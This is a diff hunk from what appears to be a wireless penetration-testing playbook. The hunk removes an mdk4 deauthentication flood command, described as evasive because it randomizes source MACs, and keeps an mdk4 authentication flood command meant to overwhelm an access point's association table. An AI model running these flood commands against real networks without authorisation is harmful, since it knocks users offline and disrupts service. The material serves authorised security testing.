@@ -91,11 +91,6 @@ HARD STOP: broadcast deauth requires posture=loud AND
 ## Step 4 — mdk4 beacon flood / auth flood (DoS testing)
 
 ```bash
-# mdk4 deauth flood (more evasive — randomizes source MACs)
-sudo mdk4 <mon-iface> d \
-    -B <BSSID> \
-    -c <CHANNEL>
-
 # mdk4 auth flood (overwhelms AP's association table)
 sudo mdk4 <mon-iface> a \
     -a <BSSID>
